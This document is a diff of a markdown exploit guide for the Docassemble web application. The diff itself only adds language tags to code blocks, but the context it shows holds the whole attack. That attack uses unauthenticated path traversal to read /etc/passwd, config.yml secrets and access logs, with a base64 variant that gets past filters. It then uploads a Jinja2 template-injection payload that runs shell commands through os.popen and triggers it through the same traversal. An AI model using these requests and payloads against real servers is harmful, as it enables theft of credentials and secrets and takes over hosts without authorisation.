@@ -25,14 +25,14 @@ path.
 
 ### Step 1: Confirm Path Traversal via Unauth File Read
 
-```
+```http
 GET /interview?i=/etc/hostname HTTP/1.1
 Host: target.example.com
 ```
 
 Base64 `state` param (bypasses naive string filters):
 
-```
+```http
 GET /interview?state=L2V0Yy9wYXNzd2Q= HTTP/1.1
 Host: target.example.com
 # state decodes to: /etc/passwd
@@ -40,7 +40,7 @@ Host: target.example.com
 
 ### Step 2: Read Sensitive Configs
 
-```
+```http
 GET /interview?i=/usr/share/docassemble/config/config.yml HTTP/1.1
 Host: target.example.com
 # Flask secret keys, OAuth creds, cloud storage, API tokens
@@ -48,7 +48,7 @@ Host: target.example.com
 
 ### Step 3: Extract Credentials from Access Logs
 
-```
+```http
 GET /interview?i=/usr/share/docassemble/log/access.log HTTP/1.1
 Host: target.example.com
 ```
@@ -58,14 +58,14 @@ Host: target.example.com
 1. Upload SSTI payload (`# use jinja` magic comment required for `update()`
    template rendering):
 
-```
+```text
 # use jinja
 {{ self.__init__.__globals__.__builtins__.__import__('os').popen('id').read() }}
 ```
 
 1. Uploads stored at predictable path:
 
-```
+```text
 /usr/share/docassemble/files/000/000/000/<hex-id>/file.<ext>
 ```
 
@@ -73,7 +73,7 @@ Decimal upload ID visible in `/uploadedfile/<decimal-id>/` URL → convert to he
 
 1. Use traversal to force Jinja2 render:
 
-```
+```http
 GET /interview?i=/usr/share/docassemble/files/000/000/000/008/file.payload HTTP/1.1
 Host: target.example.com
 ```
@@ -82,14 +82,14 @@ Host: target.example.com
 
 **LFI confirmation:**
 
-```
+```http
 GET /interview?i=/etc/passwd HTTP/1.1
 # Server returns Docassemble error page with /etc/passwd contents in exception trace
 ```
 
 **SSTI trigger (post-upload):**
 
-```
+```http
 GET /interview?i=/usr/share/docassemble/files/000/000/000/008/file.payload HTTP/1.1
 # Response: command output (uid=...) rendered inline in error page
 ```
